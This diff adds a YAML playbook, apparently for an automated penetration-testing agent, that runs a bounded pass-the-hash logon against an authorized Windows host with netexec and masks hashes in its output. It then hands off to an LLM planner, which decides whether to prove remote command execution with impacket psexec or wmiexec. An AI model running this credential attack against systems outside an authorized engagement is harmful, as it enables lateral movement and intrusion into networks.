@@ -1,0 +1,95 @@
+id: ad-pass-the-hash
+match:
+  goal_type: [exploit, post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Pass-the-hash validation against authorized {host}. The NT hash is supplied only as the 0600 handle {hash_file}, read into a variable and never echoed; every tool line is masked so NTLM hashes, Kerberos blobs and password values cannot reach stdout. netexec performs at most two SMB authentication attempts, spaced by delay_seconds and stopped after repeated failures, so a directory lockout policy sees a bounded number of failures. A successful logon is a foothold lead, not an execution step: remote command execution is a planner decision."
+vars:
+  - username
+  - domain
+  - hash_file
+noise: 4
+entry: low-priv-creds
+produces:
+  - foothold
+reversible: false
+preconditions:
+  - target-authorization-confirmed
+  - credential-handle-present
+  - smb-reachable
+steps:
+  - tool: bash
+    params:
+      command: |
+        for b in bash nxc netexec impacket-psexec psexec.py impacket-wmiexec wmiexec.py nmap; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v nxc >/dev/null 2>&1 && ! command -v netexec >/dev/null 2>&1; then
+          echo "skip=ad-pass-the-hash missing=netexec"
+          exit 0
+        fi
+        command -v nxc >/dev/null 2>&1 || command -v netexec >/dev/null 2>&1 || echo "netexec=absent pth=skipped"
+      guard_tools: "bash nxc netexec impacket-psexec psexec.py impacket-wmiexec wmiexec.py nmap"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+    transport: proxy
+  - tool: bash
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/(\$krb5(tgs|asrep)\$)[^[:space:]]+/\1***masked***/g; s/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        h=""
+        if [ -r "{hash_file}" ]; then h=$(tr -d '\r\n' < "{hash_file}"); fi
+        if [ -z "$h" ]; then
+          echo "hash_handle=absent pth=skipped"
+          exit 0
+        fi
+        nx=""
+        for c in nxc netexec; do
+          command -v "$c" >/dev/null 2>&1 && { nx=$c; break; }
+        done
+        [ -n "$nx" ] || { echo "netexec=absent pth=skipped"; exit 0; }
+        attempt=0
+        failures=0
+        max_attempts=2
+        delay_seconds=2
+        stop_after_failures=2
+        while [ "$attempt" -lt "$max_attempts" ]; do
+          attempt=$((attempt + 1))
+          out=$(timeout 45 "$nx" smb "{host}" -u "{username}" -d "{domain}" -H "$h" 2>&1)
+          printf '%s\n' "$out" | mask_secret | head -n 40
+          if printf '%s' "$out" | grep -qE 'Pwn3d!|STATUS_SUCCESS'; then
+            echo "pth_validated=yes attempts=$attempt"
+            break
+          fi
+          failures=$((failures + 1))
+          if [ "$failures" -ge "$stop_after_failures" ]; then
+            echo "pth_stopped=repeated_failures failures=$failures attempts=$attempt"
+            break
+          fi
+          sleep "$delay_seconds"
+        done
+        echo "pth_done=attempts=$attempt failures=$failures max_attempts=$max_attempts delay_seconds=$delay_seconds"
+      max_attempts: 2
+      delay_seconds: 2
+      stop_after_failures: 2
+    needs_llm: false
+    timeout_seconds: 120
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Use the masked pass-the-hash validation for {host}. If pth_validated=yes, decide whether one bounded non-persistent remote command proof (impacket psexec/wmiexec with the credential handle) is in scope; record the logon event as irreversible evidence and never print or persist the NT hash. If pth_validated=no, decide whether a different account handle is worth one more bounded attempt.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
